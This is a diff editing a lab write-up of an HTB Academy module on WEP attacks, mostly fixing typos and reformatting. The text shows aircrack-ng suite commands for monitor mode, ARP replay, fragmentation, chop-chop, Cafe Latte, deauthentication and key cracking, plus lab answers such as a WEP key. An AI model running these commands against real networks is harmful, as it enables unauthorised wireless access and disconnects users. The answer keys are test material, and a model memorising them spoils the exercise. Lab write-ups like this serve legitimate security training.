@@ -59,8 +59,7 @@ In this module, we conduct a technical analysis of WEP cryptanalytic attacks. We
 #### Technical Methodology & Exploit Execution:
 
 ```bash
-xfreerdp /v:<Target IP> /u:<username> /p:<password>
-/dynamic-resolution
+xfreerdp /v:<Target IP> /u:<username> /p:<password> /dynamic-resolution
 ```
 
 this operation will be referred throughout the writeup as 'RDP login'.
@@ -68,13 +67,17 @@ the default credentials are 'wifi:wifi', unless specified otherwise.
 
 WEP Encryption
 Seed Generation and the RC4 Algorithm:
-Question: Repeat the example shown in the section, and submit DONE as the
-answer when finished.
-Answer: DONE
-Method: execution of the script from the section's guide:
+> **Lab Question**: Repeat the example shown in the section, and submit DONE as the answer when finished.
+>
+> **Flag / Answer**: `DONE`
+{: .prompt-info }
+
+#### Technical Methodology & Exploit Execution:
+
+Execution of the script from the section's guide:
 
 ![Figure 1.1 — Lab execution and output verification (Page 1)](/assets/images/posts/htb-academy/wired-equivalent-privacy-wep-attacks/p001_01.jpg)
-*_Figure 1.1 — Lab execution and output verification (Page 1)_*
+*Figure 1.1 — Lab execution and output verification (Page 1)*
 
 
 ### CRC32 Generation (WEP's ICV Algorithm)
@@ -91,17 +94,21 @@ running the script in the section's guide (after setting the
 
 
 Putting Together the Algorithms:
-Question: Run the script shown in the section and change the plaintext to
-HackTheWifi. What is the output value of the CRC32 Checksum?
-Answer: 2780581187
-Method: running the script in the section's guide (after setting the
+> **Lab Question**: Run the script shown in the section and change the plaintext to HackTheWifi. What is the output value of the CRC32 Checksum?
+>
+> **Flag / Answer**: `2780581187`
+{: .prompt-info }
+
+#### Technical Methodology & Exploit Execution:
+
+Running the script in the section's guide (after setting the
 'HackTheWifi' as the parameter):
 
 ![Figure 2.1 — Lab execution and output verification (Page 2)](/assets/images/posts/htb-academy/wired-equivalent-privacy-wep-attacks/p002_01.jpg)
-*_Figure 2.1 — Lab execution and output verification (Page 2)_*
+*Figure 2.1 — Lab execution and output verification (Page 2)*
 
 ![Figure 2.2 — Lab execution and output verification (Page 2)](/assets/images/posts/htb-academy/wired-equivalent-privacy-wep-attacks/p002_02.jpg)
-*_Figure 2.2 — Lab execution and output verification (Page 2)_*
+*Figure 2.2 — Lab execution and output verification (Page 2)*
 
 
 ### Finding the Initialization Vector with Wireshark
@@ -113,15 +120,12 @@ Method: running the script in the section's guide (after setting the
 
 #### Technical Methodology & Exploit Execution:
 
-First, lets open the packet in the target machine:
+First, let's open the packet in the target machine:
 wireshark /opt/IV-Wireshark.pcap
-and open packet 14 – 'IEEE 802.11 Data'  →  'WEP parameters' , there we will
-```bash
-find the initialization vector:
-```
+and open packet 14 – 'IEEE 802.11 Data'  →  'WEP parameters' , there we will find the initialization vector:
 
 ![Figure 3.1 — Lab execution and output verification (Page 3)](/assets/images/posts/htb-academy/wired-equivalent-privacy-wep-attacks/p003_01.jpg)
-*_Figure 3.1 — Lab execution and output verification (Page 3)_*
+*Figure 3.1 — Lab execution and output verification (Page 3)*
 
 
 ### ARP Request Replay Attack
@@ -133,13 +137,13 @@ find the initialization vector:
 
 #### Technical Methodology & Exploit Execution:
 
-First, lets set the monitoring mode on
+First, let's set the monitoring mode on
 ```bash
 sudo airmon-ng start wlan0;
 ```
 
 
-Now, lets scan for available networks on channel 1 (as instructed, we go for
+Now, let's scan for available networks on channel 1 (as instructed, we go for
 channel 1). We will save the result in a file 'WEP-01.cap':
 ```bash
 sudo airodump-ng wlan0mon -c 1 -w WEP
@@ -149,10 +153,10 @@ sudo airodump-ng wlan0mon -c 1 -w WEP
 We got the client's MAC address 'B6:5F:C5:21:CF:85'.
 
 ![Figure 4.1 — Lab execution and output verification (Page 4)](/assets/images/posts/htb-academy/wired-equivalent-privacy-wep-attacks/p004_01.png)
-*_Figure 4.1 — Lab execution and output verification (Page 4)_*
+*Figure 4.1 — Lab execution and output verification (Page 4)*
 
 ![Figure 4.2 — Lab execution and output verification (Page 4)](/assets/images/posts/htb-academy/wired-equivalent-privacy-wep-attacks/p004_02.jpg)
-*_Figure 4.2 — Lab execution and output verification (Page 4)_*
+*Figure 4.2 — Lab execution and output verification (Page 4)*
 
 
 Now, we keep the scan running and open a new terminal.
@@ -177,10 +181,10 @@ keep the network scan running. *
 And obtain the key!
 
 ![Figure 5.1 — Lab execution and output verification (Page 5)](/assets/images/posts/htb-academy/wired-equivalent-privacy-wep-attacks/p005_01.jpg)
-*_Figure 5.1 — Lab execution and output verification (Page 5)_*
+*Figure 5.1 — Lab execution and output verification (Page 5)*
 
 ![Figure 5.2 — Lab execution and output verification (Page 5)](/assets/images/posts/htb-academy/wired-equivalent-privacy-wep-attacks/p005_02.jpg)
-*_Figure 5.2 — Lab execution and output verification (Page 5)_*
+*Figure 5.2 — Lab execution and output verification (Page 5)*
 
 
 ### Fragmentation Attack
@@ -192,7 +196,7 @@ And obtain the key!
 
 #### Technical Methodology & Exploit Execution:
 
-we wills start by setting monitor mode on and scanning channel 1 as
+we will start by setting monitor mode on and scanning channel 1 as
 done on previous section, outputting the results to 'WEP-10.cap'
 ```bash
 sudo airmon-ng start wlan0;
@@ -212,7 +216,7 @@ sudo aireplay-ng -5 -b D8:D6:3D:EB:29:D5 -h
 E2:81:4B:44:26:DE wlan0mon
 
 ![Figure 6.1 — Lab execution and output verification (Page 6)](/assets/images/posts/htb-academy/wired-equivalent-privacy-wep-attacks/p006_01.jpg)
-*_Figure 6.1 — Lab execution and output verification (Page 6)_*
+*Figure 6.1 — Lab execution and output verification (Page 6)*
 
 
 We enter 'y' for the prompt
@@ -235,13 +239,13 @@ sudo aireplay-ng -2 -r forgedarp.cap -h E2:81:4B:44:26:DE
 wlan0mon
 
 ![Figure 7.1 — Lab execution and output verification (Page 7)](/assets/images/posts/htb-academy/wired-equivalent-privacy-wep-attacks/p007_01.jpg)
-*_Figure 7.1 — Lab execution and output verification (Page 7)_*
+*Figure 7.1 — Lab execution and output verification (Page 7)*
 
 ![Figure 7.2 — Lab execution and output verification (Page 7)](/assets/images/posts/htb-academy/wired-equivalent-privacy-wep-attacks/p007_02.jpg)
-*_Figure 7.2 — Lab execution and output verification (Page 7)_*
+*Figure 7.2 — Lab execution and output verification (Page 7)*
 
 ![Figure 7.3 — Lab execution and output verification (Page 7)](/assets/images/posts/htb-academy/wired-equivalent-privacy-wep-attacks/p007_03.jpg)
-*_Figure 7.3 — Lab execution and output verification (Page 7)_*
+*Figure 7.3 — Lab execution and output verification (Page 7)*
 
 
 We will keep this running, and open a new terminal – where we will run the
@@ -262,13 +266,13 @@ sudo aircrack-ng -b D8:D6:3D:EB:29:D5 WEP-01.cap
 ```
 
 ![Figure 8.1 — Lab execution and output verification (Page 8)](/assets/images/posts/htb-academy/wired-equivalent-privacy-wep-attacks/p008_01.jpg)
-*_Figure 8.1 — Lab execution and output verification (Page 8)_*
+*Figure 8.1 — Lab execution and output verification (Page 8)*
 
 ![Figure 8.2 — Lab execution and output verification (Page 8)](/assets/images/posts/htb-academy/wired-equivalent-privacy-wep-attacks/p008_02.jpg)
-*_Figure 8.2 — Lab execution and output verification (Page 8)_*
+*Figure 8.2 — Lab execution and output verification (Page 8)*
 
 ![Figure 8.3 — Lab execution and output verification (Page 8)](/assets/images/posts/htb-academy/wired-equivalent-privacy-wep-attacks/p008_03.jpg)
-*_Figure 8.3 — Lab execution and output verification (Page 8)_*
+*Figure 8.3 — Lab execution and output verification (Page 8)*
 
 
 ### Korek Chop Chop Attack
@@ -280,7 +284,7 @@ sudo aircrack-ng -b D8:D6:3D:EB:29:D5 WEP-01.cap
 
 #### Technical Methodology & Exploit Execution:
 
-we wills start by setting monitor mode on and scanning channel 1 as
+we will start by setting monitor mode on and scanning channel 1 as
 done on previous sections, outputting the results to 'WEP-10.cap'
 ```bash
 sudo airmon-ng start wlan0;
@@ -291,8 +295,8 @@ sudo airodump-ng wlan0mon -c 1 -w WEP;
 The network BSSID is 'D8:D6:3D:EB:29:D5' and the client MAC connected to
 that network is '92:5B:D0:15:DB:2E'.
 
-Lets keep this running and open a new terminal.
-On the new terminal – lets start the 'KoreK chop chop' attack – denoted by the
+Let's keep this running and open a new terminal.
+On the new terminal – let's start the 'KoreK chop chop' attack – denoted by the
 flag '-4' on the tool 'aireplay-ng':
 ```bash
 sudo aireplay-ng -4 -b D8:D6:3D:EB:29:D5 -h
@@ -300,7 +304,7 @@ sudo aireplay-ng -4 -b D8:D6:3D:EB:29:D5 -h
 66:F9:21:A0:9C:DB wlan0mon
 
 ![Figure 9.1 — Lab execution and output verification (Page 9)](/assets/images/posts/htb-academy/wired-equivalent-privacy-wep-attacks/p009_01.jpg)
-*_Figure 9.1 — Lab execution and output verification (Page 9)_*
+*Figure 9.1 — Lab execution and output verification (Page 9)*
 
 
 Enter y on prompt:
@@ -314,16 +318,16 @@ We get 2 files as an output – 'replay_dec-1228-155230.cap' and 'replay_dec-
 1228-155230.xor'.
 
 ![Figure 10.1 — Lab execution and output verification (Page 10)](/assets/images/posts/htb-academy/wired-equivalent-privacy-wep-attacks/p010_01.jpg)
-*_Figure 10.1 — Lab execution and output verification (Page 10)_*
+*Figure 10.1 — Lab execution and output verification (Page 10)*
 
 ![Figure 10.2 — Lab execution and output verification (Page 10)](/assets/images/posts/htb-academy/wired-equivalent-privacy-wep-attacks/p010_02.jpg)
-*_Figure 10.2 — Lab execution and output verification (Page 10)_*
+*Figure 10.2 — Lab execution and output verification (Page 10)*
 
 ![Figure 10.3 — Lab execution and output verification (Page 10)](/assets/images/posts/htb-academy/wired-equivalent-privacy-wep-attacks/p010_03.jpg)
-*_Figure 10.3 — Lab execution and output verification (Page 10)_*
+*Figure 10.3 — Lab execution and output verification (Page 10)*
 
 
-First – lets analyze the .cap file with tcpdump to obtain source and sestination
+First – let's analyze the .cap file with tcpdump to obtain source and destination
 IP addresses:
 ```bash
 sudo tcpdump -s 0 -n -e -r replay_dec-1228-155230.cap
@@ -335,7 +339,7 @@ client IP .
 And the IP '192.168.1.1' is the destination IP , or more specifically for this case –
 the access point (the network) IP .
 
-Now lets forge an ARP packets, where the '-k' flag will be the access point IP
+Now let's forge an ARP packets, where the '-k' flag will be the access point IP
 ('192.168.1.1'), and the '-l' flag will be the client's IP ('192.168.1.75')
 ```bash
 sudo packetforge-ng -0 -a D8:D6:3D:EB:29:D5 -h
@@ -345,7 +349,7 @@ replay_dec-1228-155230.xor -w forgedarp.cap
 the output of the command will be directed to 'forgedarp.cap':
 
 
-Now lets start the replay attack:
+Now let's start the replay attack:
 ```bash
 sudo aireplay-ng -2 -r forgedarp.cap -h 92:5B:D0:15:DB:2E
 ```
@@ -353,10 +357,10 @@ wlan0mon
 (enter 'y' on prompt):
 
 ![Figure 11.1 — Lab execution and output verification (Page 11)](/assets/images/posts/htb-academy/wired-equivalent-privacy-wep-attacks/p011_01.jpg)
-*_Figure 11.1 — Lab execution and output verification (Page 11)_*
+*Figure 11.1 — Lab execution and output verification (Page 11)*
 
 ![Figure 11.2 — Lab execution and output verification (Page 11)](/assets/images/posts/htb-academy/wired-equivalent-privacy-wep-attacks/p011_02.jpg)
-*_Figure 11.2 — Lab execution and output verification (Page 11)_*
+*Figure 11.2 — Lab execution and output verification (Page 11)*
 
 
 While the attack is running, on a new terminal – we run the arp request replay
@@ -372,13 +376,13 @@ sudo aircrack-ng -b D8:D6:3D:EB:29:D5 WEP-01.cap
 ```
 
 ![Figure 12.1 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/wired-equivalent-privacy-wep-attacks/p012_01.jpg)
-*_Figure 12.1 — Lab execution and output verification (Page 12)_*
+*Figure 12.1 — Lab execution and output verification (Page 12)*
 
 ![Figure 12.2 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/wired-equivalent-privacy-wep-attacks/p012_02.jpg)
-*_Figure 12.2 — Lab execution and output verification (Page 12)_*
+*Figure 12.2 — Lab execution and output verification (Page 12)*
 
 ![Figure 12.3 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/wired-equivalent-privacy-wep-attacks/p012_03.png)
-*_Figure 12.3 — Lab execution and output verification (Page 12)_*
+*Figure 12.3 — Lab execution and output verification (Page 12)*
 
 
 ### The Cafe Latte Attack
@@ -390,7 +394,7 @@ sudo aircrack-ng -b D8:D6:3D:EB:29:D5 WEP-01.cap
 
 #### Technical Methodology & Exploit Execution:
 
-we wills start by setting monitor mode on and scanning channel 1 as
+we will start by setting monitor mode on and scanning channel 1 as
 done on previous sections, outputting the results to 'WEP-10.cap'
 ```bash
 sudo airmon-ng start wlan0;
@@ -413,10 +417,10 @@ sudo aireplay-ng -6 -D -b D8:D6:3D:EB:29:D5 -h
 We keep this running as well and open a new terminal – where we run
 
 ![Figure 13.1 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/wired-equivalent-privacy-wep-attacks/p013_01.jpg)
-*_Figure 13.1 — Lab execution and output verification (Page 13)_*
+*Figure 13.1 — Lab execution and output verification (Page 13)*
 
 ![Figure 13.2 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/wired-equivalent-privacy-wep-attacks/p013_02.jpg)
-*_Figure 13.2 — Lab execution and output verification (Page 13)_*
+*Figure 13.2 — Lab execution and output verification (Page 13)*
 
 
 ```bash
@@ -430,7 +434,11 @@ to create fake access point to the network:
 which as you can see – was done several times. *
 
 Next – on a new terminal (while we keep the fake access point running) – we
+
+```bash
 run
+```
+
 ```bash
 sudo aireplay-ng -0 10 -a D8:D6:3D:EB:29:D5 -c
 2E:CF:5C:AC:F6:9D  wlan0mon
@@ -446,13 +454,13 @@ sudo aircrack-ng -b D8:D6:3D:EB:29:D5 WEP-01.cap
 ```
 
 ![Figure 14.1 — Lab execution and output verification (Page 14)](/assets/images/posts/htb-academy/wired-equivalent-privacy-wep-attacks/p014_01.jpg)
-*_Figure 14.1 — Lab execution and output verification (Page 14)_*
+*Figure 14.1 — Lab execution and output verification (Page 14)*
 
 ![Figure 14.2 — Lab execution and output verification (Page 14)](/assets/images/posts/htb-academy/wired-equivalent-privacy-wep-attacks/p014_02.jpg)
-*_Figure 14.2 — Lab execution and output verification (Page 14)_*
+*Figure 14.2 — Lab execution and output verification (Page 14)*
 
 ![Figure 14.3 — Lab execution and output verification (Page 14)](/assets/images/posts/htb-academy/wired-equivalent-privacy-wep-attacks/p014_03.png)
-*_Figure 14.3 — Lab execution and output verification (Page 14)_*
+*Figure 14.3 — Lab execution and output verification (Page 14)*
 
 
 ### Additional WEP Cracking
@@ -474,10 +482,10 @@ aircrack-ng -K /opt/WEP.ivs
 *
 
 ![Figure 15.1 — Lab execution and output verification (Page 15)](/assets/images/posts/htb-academy/wired-equivalent-privacy-wep-attacks/p015_01.jpg)
-*_Figure 15.1 — Lab execution and output verification (Page 15)_*
+*Figure 15.1 — Lab execution and output verification (Page 15)*
 
 ![Figure 15.2 — Lab execution and output verification (Page 15)](/assets/images/posts/htb-academy/wired-equivalent-privacy-wep-attacks/p015_02.jpg)
-*_Figure 15.2 — Lab execution and output verification (Page 15)_*
+*Figure 15.2 — Lab execution and output verification (Page 15)*
 
 
 > **Lab Question (Page 16)**: Perform the advanced WEP cracking as described in this section to decrypt the file located at "/opt/WEP-01.cap" and submit the 5-character password.
@@ -498,10 +506,10 @@ sudo python3 script.py
 *
 
 ![Figure 16.1 — Lab execution and output verification (Page 16)](/assets/images/posts/htb-academy/wired-equivalent-privacy-wep-attacks/p016_01.jpg)
-*_Figure 16.1 — Lab execution and output verification (Page 16)_*
+*Figure 16.1 — Lab execution and output verification (Page 16)*
 
 ![Figure 16.2 — Lab execution and output verification (Page 16)](/assets/images/posts/htb-academy/wired-equivalent-privacy-wep-attacks/p016_02.jpg)
-*_Figure 16.2 — Lab execution and output verification (Page 16)_*
+*Figure 16.2 — Lab execution and output verification (Page 16)*
 
 
 ### Capstone: Skills Assessment
@@ -513,7 +521,7 @@ sudo python3 script.py
 
 #### Technical Methodology & Exploit Execution:
 
-we wills start by setting monitor mode on and scanning channel 1 as
+we will start by setting monitor mode on and scanning channel 1 as
 done on previous sections, outputting the results to 'WEP-10.cap'
 ```bash
 sudo airmon-ng start wlan0;
@@ -523,9 +531,14 @@ sudo airodump-ng wlan0mon -c 1 -w WEP;
 
 And we take the ESSID – the network's name.
 
-Question: What is the WEP KEY for this network? (Format: XX:XX:XX:XX:XX)
-Answer: 1B:2A:5A:4C:6A
-Method: we can notice from the screenshot above that the BSSID of the
+> **Lab Question**: What is the WEP KEY for this network? (Format: XX:XX:XX:XX:XX)
+>
+> **Flag / Answer**: `1B:2A:5A:4C:6A`
+{: .prompt-info }
+
+#### Technical Methodology & Exploit Execution:
+
+We can notice from the screenshot above that the BSSID of the
 network is 'B2:A6:3D:EB:23:A3', and the MAC address of the client is
 '32:78:B4:75:26:90'.
 
@@ -537,7 +550,7 @@ sudo aireplay-ng -4 -b B2:A6:3D:EB:23:A3 -h
 32:78:B4:75:26:90 wlan0mon
 
 ![Figure 17.1 — Lab execution and output verification (Page 17)](/assets/images/posts/htb-academy/wired-equivalent-privacy-wep-attacks/p017_01.jpg)
-*_Figure 17.1 — Lab execution and output verification (Page 17)_*
+*Figure 17.1 — Lab execution and output verification (Page 17)*
 
 
 *
@@ -554,16 +567,16 @@ sudo packetforge-ng -0 -a B2:A6:3D:EB:23:A3 -h
 replay_dec-1229-113102.xor -w forgedarp.cap
 
 ![Figure 18.1 — Lab execution and output verification (Page 18)](/assets/images/posts/htb-academy/wired-equivalent-privacy-wep-attacks/p018_01.jpg)
-*_Figure 18.1 — Lab execution and output verification (Page 18)_*
+*Figure 18.1 — Lab execution and output verification (Page 18)*
 
 ![Figure 18.2 — Lab execution and output verification (Page 18)](/assets/images/posts/htb-academy/wired-equivalent-privacy-wep-attacks/p018_02.jpg)
-*_Figure 18.2 — Lab execution and output verification (Page 18)_*
+*Figure 18.2 — Lab execution and output verification (Page 18)*
 
 ![Figure 18.3 — Lab execution and output verification (Page 18)](/assets/images/posts/htb-academy/wired-equivalent-privacy-wep-attacks/p018_03.jpg)
-*_Figure 18.3 — Lab execution and output verification (Page 18)_*
+*Figure 18.3 — Lab execution and output verification (Page 18)*
 
 ![Figure 18.4 — Lab execution and output verification (Page 18)](/assets/images/posts/htb-academy/wired-equivalent-privacy-wep-attacks/p018_04.jpg)
-*_Figure 18.4 — Lab execution and output verification (Page 18)_*
+*Figure 18.4 — Lab execution and output verification (Page 18)*
 
 
 Next – we run the interactive packet replay:
@@ -582,10 +595,10 @@ sudo aireplay-ng -3 -b B2:A6:3D:EB:23:A3 -h
 in here the value is 1.
 
 ![Figure 19.1 — Lab execution and output verification (Page 19)](/assets/images/posts/htb-academy/wired-equivalent-privacy-wep-attacks/p019_01.jpg)
-*_Figure 19.1 — Lab execution and output verification (Page 19)_*
+*Figure 19.1 — Lab execution and output verification (Page 19)*
 
 ![Figure 19.2 — Lab execution and output verification (Page 19)](/assets/images/posts/htb-academy/wired-equivalent-privacy-wep-attacks/p019_02.jpg)
-*_Figure 19.2 — Lab execution and output verification (Page 19)_*
+*Figure 19.2 — Lab execution and output verification (Page 19)*
 
 
 > **Lab Question (Page 20)**: Connect to the WiFi network using the found key and retrieve the flag from 192.168.1.1.
@@ -604,13 +617,13 @@ sudo airmon-ng stop wlan0mon;
 Once the monitoring is stopped – we can connect to 'PixelForge':
 
 ![Figure 20.1 — Lab execution and output verification (Page 20)](/assets/images/posts/htb-academy/wired-equivalent-privacy-wep-attacks/p020_01.png)
-*_Figure 20.1 — Lab execution and output verification (Page 20)_*
+*Figure 20.1 — Lab execution and output verification (Page 20)*
 
 ![Figure 20.2 — Lab execution and output verification (Page 20)](/assets/images/posts/htb-academy/wired-equivalent-privacy-wep-attacks/p020_02.jpg)
-*_Figure 20.2 — Lab execution and output verification (Page 20)_*
+*Figure 20.2 — Lab execution and output verification (Page 20)*
 
 ![Figure 20.3 — Lab execution and output verification (Page 20)](/assets/images/posts/htb-academy/wired-equivalent-privacy-wep-attacks/p020_03.jpg)
-*_Figure 20.3 — Lab execution and output verification (Page 20)_*
+*Figure 20.3 — Lab execution and output verification (Page 20)*
 
 
 And enter the obtained key (without the colons):
@@ -621,13 +634,13 @@ And enter the obtained key (without the colons):
 And obtain the flag:
 
 ![Figure 21.1 — Lab execution and output verification (Page 21)](/assets/images/posts/htb-academy/wired-equivalent-privacy-wep-attacks/p021_01.jpg)
-*_Figure 21.1 — Lab execution and output verification (Page 21)_*
+*Figure 21.1 — Lab execution and output verification (Page 21)*
 
 ![Figure 21.2 — Lab execution and output verification (Page 21)](/assets/images/posts/htb-academy/wired-equivalent-privacy-wep-attacks/p021_02.jpg)
-*_Figure 21.2 — Lab execution and output verification (Page 21)_*
+*Figure 21.2 — Lab execution and output verification (Page 21)*
 
 ![Figure 21.3 — Lab execution and output verification (Page 21)](/assets/images/posts/htb-academy/wired-equivalent-privacy-wep-attacks/p021_03.jpg)
-*_Figure 21.3 — Lab execution and output verification (Page 21)_*
+*Figure 21.3 — Lab execution and output verification (Page 21)*
 
 
 ---
